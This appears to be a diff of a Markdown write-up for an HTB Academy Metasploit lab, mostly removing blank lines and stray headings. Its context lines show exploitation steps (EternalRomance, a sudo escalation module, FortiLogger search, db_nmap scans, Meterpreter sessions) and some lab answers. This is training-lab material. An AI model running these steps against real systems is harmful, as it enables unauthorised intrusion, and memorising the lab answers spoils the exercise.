@@ -68,7 +68,6 @@ Framework (MSF).'
 *_Figure 1.1 — Lab execution and output verification (Page 1)_*
 
 
-
 ### Modules
 
 > **Lab Question (Page 2)**: Use the Metasploit-Framework to exploit the target with EternalRomance. Find the flag.txt file on Administrator's desktop and submit the contents as the answer.
@@ -101,9 +100,6 @@ search EternalRomance
 *_Figure 2.2 — Lab execution and output verification (Page 2)_*
 
 
-
-### means reconnaissance actions
-
 There are 2 options – option #0 – exploit, and option #1 – auxiliary, which
 means reconnaissance actions:
 *from the section's module:
@@ -113,7 +109,6 @@ We go for the exploit. Meaning we have to choose the #0 option:
 ```bash
 use 0
 ```
-
 
 
 Now we will enter 'options' to see what inputs we need to place:
@@ -128,9 +123,6 @@ options
 ![Figure 3.3 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p003_03.jpg)
 *_Figure 3.3 — Lab execution and output verification (Page 3)_*
 
-
-
-### So lets do just that
 
 We can see what is required and what is not required.
 Some of the required properties are alreadu filled with default values such aas
@@ -157,9 +149,6 @@ set RHOSTS <target-IP>
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p004_03.jpg)
 *_Figure 4.3 — Lab execution and output verification (Page 4)_*
 
-
-
-### Now that all is ready, lets run the exploit. We can use
 
 When we are finished settings the values, it is a good practice to re-run
 'options' to confirmed that all propertied are configured to the correct values.
@@ -195,9 +184,6 @@ Desktop:
 *_Figure 5.2 — Lab execution and output verification (Page 5)_*
 
 
-
-### ** here is some explanation about Meterpreter
-
 ```bash
 cat C:/Users/Administrator/Desktop/flag.txt
 ```
@@ -220,7 +206,6 @@ Windows machine..
 
 ![Figure 6.4 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p006_04.png)
 *_Figure 6.4 — Lab execution and output verification (Page 6)_*
-
 
 
 ### Payloads
@@ -260,9 +245,6 @@ run
 *_Figure 7.1 — Lab execution and output verification (Page 7)_*
 
 
-
-### Lets confirm we are root first
-
 We have a shell! This time it is linux.
 meterpreter on linux is a bit annoying, so lets get us a proper bash shell:
 
@@ -288,9 +270,6 @@ We are indeed root.
 *_Figure 8.3 — Lab execution and output verification (Page 8)_*
 
 
-
-### Now, Lets look for the flag
-
 Now, Lets look for the flag:
 ```bash
 find / -type f -name flag.txt 2>/dev/null
@@ -307,7 +286,6 @@ cat /root/flag.txt
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p009_02.jpg)
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
-
 
 
 ### Sessions
@@ -335,9 +313,6 @@ for the tab's content:
 *_Figure 10.2 — Lab execution and output verification (Page 10)_*
 
 
-
-### We will go for exploit #3
-
 > **Lab Question (Page 11)**: Find the existing exploit in MSF and use it to get a shell on the target. What is the username of the user you obtained a shell with?
 >
 > **Flag / Answer**: `www-data`
@@ -364,7 +339,6 @@ set RHOSTS <target-IP>
 ```
 
 
-
 And run:
 run
 
@@ -374,9 +348,6 @@ run
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p011_02.jpg)
 *_Figure 11.2 — Lab execution and output verification (Page 11)_*
 
-
-
-### will get us the machine's user
 
 > **Lab Question (Page 12)**: The target system has an old version of Sudo running. Find the relevant exploit and get root access to the target system. Find the flag.txt file and submit the contents of it as the answer.
 >
@@ -401,9 +372,6 @@ background
 *_Figure 12.4 — Lab execution and output verification (Page 12)_*
 
 
-
-### And lets search for sudo relates exploit
-
 And lets search for sudo relates exploit:
 search sudo
 
@@ -423,7 +391,6 @@ set LHOST <attacker-IP>
 ```
 
 
-
 And run:
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p013_01.jpg)
@@ -438,9 +405,6 @@ And run:
 ![Figure 13.4 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p013_04.jpg)
 *_Figure 13.4 — Lab execution and output verification (Page 13)_*
 
-
-
-### We have a second Meterpreter session. Lets investigate
 
 run
 
@@ -467,7 +431,6 @@ well.*
 *_Figure 14.3 — Lab execution and output verification (Page 14)_*
 
 
-
 ### Meterpreter
 
 > **Lab Question (Page 15)**: Find the existing exploit in MSF and use it to get a shell on the target. What is the username of the user you obtained a shell with?
@@ -484,12 +447,10 @@ sudo service postgresql status
 ```
 
 
-
 Its inactive, lets start it:
 ```bash
 sudo systemctl start postgresql
 ```
-
 
 
 Now that it is running, lets initiliaze the msf-database:
@@ -513,9 +474,6 @@ sudo msfdb init
 ![Figure 15.4 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p015_04.jpg)
 *_Figure 15.4 — Lab execution and output verification (Page 15)_*
 
-
-
-### Now that the msf-database – lets run it
 
 Now that the msf-database – lets run it:
 ```bash
@@ -556,9 +514,6 @@ db_nmap -sV -p- -T5 -A `<target-IP>`
 *_Figure 16.4 — Lab execution and output verification (Page 16)_*
 
 
-
-### saved in the msf-database,  lets take a look
-
 We don't really need to look at the nmap scan result, as all of the results are
 saved in the msf-database,  lets take a look:
 services
@@ -575,9 +530,6 @@ The website is 'FortiLogger' web logger . Lets see if it has any vulnerabilities
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/using-the-metasploit-framework/p017_02.png)
 *_Figure 17.2 — Lab execution and output verification (Page 17)_*
 
-
-
-### Lets set the attacker machine and target machine
 
 search FortiLogger
 
